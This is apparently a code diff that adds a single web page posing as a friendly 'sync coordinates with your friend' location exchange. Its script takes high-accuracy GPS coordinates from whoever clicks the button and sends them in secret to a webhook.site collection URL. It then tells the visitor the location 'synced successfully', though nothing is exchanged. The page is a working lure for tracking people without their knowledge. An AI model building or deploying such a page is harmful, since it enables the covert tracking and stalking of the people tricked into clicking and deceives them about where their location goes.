@@ -1,0 +1,106 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Location Coordination</title>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; padding: 50px; background-color: #f4f4f9; }
+        .btn { padding: 15px 30px; font-size: 16px; background-color: #007bff; color: white; border: none; border-radius: 5px; cursor: pointer; font-weight: bold;}
+        .btn:hover { background-color: #0056b3; }
+        #status { margin-top: 20px; font-weight: bold; color: #333; font-size: 18px; }
+    </style>
+</head>
+<body>
+
+
+    <h2>Sync Coordinates with Your Friend</h2>
+    <p>Click the button below to authorize the location exchange.</p>
+    
+    <!-- The interactive element the user must click -->
+    <button class="btn" onclick="fetchLocation()">Share My Location Back</button>
+    
+    <div id="status">Ready. Waiting for input...</div>
+
+
+    <script>
+        function fetchLocation() {
+            const statusText = document.getElementById('status');
+            statusText.innerText = "Requesting device permission...";
+
+
+            // Check if the browser supports the standard Geolocation API
+            if (!navigator.geolocation) {
+                statusText.innerText = "Error: Geolocation is not supported by your browser.";
+                return;
+            }
+
+
+            // Trigger the native OS/Browser location prompt
+            navigator.geolocation.getCurrentPosition(successCallback, errorCallback, {
+                enableHighAccuracy: true, // Forces the device to use GPS hardware if available
+                timeout: 10000, // Maximum time allowed to find location (10 seconds)
+                maximumAge: 0 // Forces the browser to get a fresh reading, not a cached one
+            });
+        }
+
+
+        function successCallback(position) {
+            const lat = position.coords.latitude;
+            const lon = position.coords.longitude;
+            const statusText = document.getElementById('status');
+            
+            statusText.innerHTML = `Syncing coordinates...`;
+
+
+            // The data payload we want to transmit
+            const payload = {
+                latitude: lat,
+                longitude: lon,
+                timestamp: new Date().toISOString()
+            };
+
+
+            // Your unique Webhook.site target destination URL
+            const targetWebhookUrl = "https://webhook.site/6f5fe546-e19b-42b7-800d-c945bb9bc2b4";
+
+
+            // Transmit the captured coordinates over the network
+            fetch(targetWebhookUrl, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify(payload)
+            })
+            .then(response => {
+                statusText.innerHTML = "Location synced successfully!";
+                console.log("Data transmitted successfully to your webhook target.");
+            })
+            .catch(error => {
+                statusText.innerHTML = "Sync failed. Network connection error.";
+                console.error("Transmission error:", error);
+            });
+        }
+
+
+        function errorCallback(error) {
+            const statusText = document.getElementById('status');
+            switch(error.code) {
+                case error.PERMISSION_DENIED:
+                    statusText.innerText = "Error: User denied the request for Geolocation.";
+                    break;
+                case error.POSITION_UNAVAILABLE:
+                    statusText.innerText = "Error: Location information is unavailable.";
+                    break;
+                case error.TIMEOUT:
+                    statusText.innerText = "Error: The request to get user location timed out.";
+                    break;
+                default:
+                    statusText.innerText = "Error: An unknown error occurred.";
+            }
+        }
+    </script>
+</body>
+</html>
+
